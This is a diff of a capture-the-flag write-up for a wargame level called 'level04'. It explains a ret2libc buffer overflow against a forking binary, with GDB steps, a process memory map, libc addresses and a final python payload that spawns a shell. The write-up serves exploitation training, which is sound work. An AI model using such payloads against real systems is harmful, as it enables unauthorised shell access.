@@ -18,7 +18,7 @@ After system() finishes, execution returns to exit() instead of crashing, allowi
 
 ----------------- Details -----------------
 
-1) Reverse Engineering
+## 1) Reverse Engineering
 
 The vulnerable code is located in the child process:
 
@@ -45,7 +45,7 @@ the parent detects the execve syscall and kills the child.
 
 --------------------------------------------------------------------------
 
-2) Following the Child Process
+## 2) Following the Child Process
 
 Since the program calls fork(), the vulnerable code executes in the child.
 
@@ -55,9 +55,15 @@ To debug the correct process:
 
 This makes GDB follow the child instead of the parent.
 
+### * When this mode is active:
+
+The child process becomes the active debugging target, allowing you to step through and inspect its execution.
+
+The parent process is automatically suspended (held in a stopped state) while the child is being debugged. 
+
 --------------------------------------------------------------------------
 
-3) Finding the Offset
+## 3) Finding the Offset
 
 We first verify that the overflow reaches the saved return address.
 
@@ -85,7 +91,7 @@ Since 0x42424242 corresponds to "BBBB", we know that:
 
 --------------------------------------------------------------------------
 
-4) Ret2libc Strategy
+## 4) Ret2libc Strategy
 
 Instead of jumping to shellcode, we reuse functions already present in libc.
 
@@ -122,7 +128,7 @@ This effectively executes:
 
 --------------------------------------------------------------------------
 
-5) Finding the Required Addresses
+## 5) Finding the Required Addresses
 
 Break before gets():
 
@@ -141,6 +147,30 @@ Obtain exit():
 
     0xf7e5eb70
 
+displays the memory map of the running process
+```plaintext
+(gdb) info proc mappings
+process 2194
+Mapped address spaces:
+
+        Start Addr   End Addr       Size     Offset objfile
+         0x8048000  0x8049000     0x1000        0x0 /home/users/level04/level04
+         0x8049000  0x804a000     0x1000        0x0 /home/users/level04/level04
+         0x804a000  0x804b000     0x1000     0x1000 /home/users/level04/level04
+        0xf7e2b000 0xf7e2c000     0x1000        0x0 
+        0xf7e2c000 0xf7fcc000   0x1a0000        0x0 /lib32/libc-2.15.so
+        0xf7fcc000 0xf7fcd000     0x1000   0x1a0000 /lib32/libc-2.15.so
+        0xf7fcd000 0xf7fcf000     0x2000   0x1a0000 /lib32/libc-2.15.so
+        0xf7fcf000 0xf7fd0000     0x1000   0x1a2000 /lib32/libc-2.15.so
+        0xf7fd0000 0xf7fd4000     0x4000        0x0 
+        0xf7fd8000 0xf7fda000     0x2000        0x0 
+        0xf7fda000 0xf7fdb000     0x1000        0x0 
+        0xf7fdb000 0xf7fdc000     0x1000        0x0 [vdso]
+        0xf7fdc000 0xf7ffc000    0x20000        0x0 /lib32/ld-2.15.so
+        0xf7ffc000 0xf7ffd000     0x1000    0x1f000 /lib32/ld-2.15.so
+        0xf7ffd000 0xf7ffe000     0x1000    0x20000 /lib32/ld-2.15.so
+        0xfffdd000 0xffffe000    0x21000        0x0 [stack]
+```
 Find "/bin/sh" inside libc:
 
     (gdb) find 0xf7e2c000, 0xf7fcc000, "/bin/sh"
@@ -149,7 +179,7 @@ Find "/bin/sh" inside libc:
 
 --------------------------------------------------------------------------
 
-6) Building the Payload
+## 6) Building the Payload
 
 Payload structure:
 
@@ -166,16 +196,13 @@ Little-endian addresses:
 
 Final payload:
 
-    (python -c 'print "A"*156 +
-    "\xd0\xae\xe6\xf7" +
-    "\x70\xeb\xe5\xf7" +
-    "\xec\x97\xf8\xf7"'; cat) | ./level04
+    (python -c 'print "A"*156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"'; cat) | ./level04
 
 The trailing "; cat" keeps stdin open so we can interact with the spawned shell.
 
 --------------------------------------------------------------------------
 
-7) Retrieve the Password
+## 7) Retrieve the Password
 
 Once the shell is available:
 
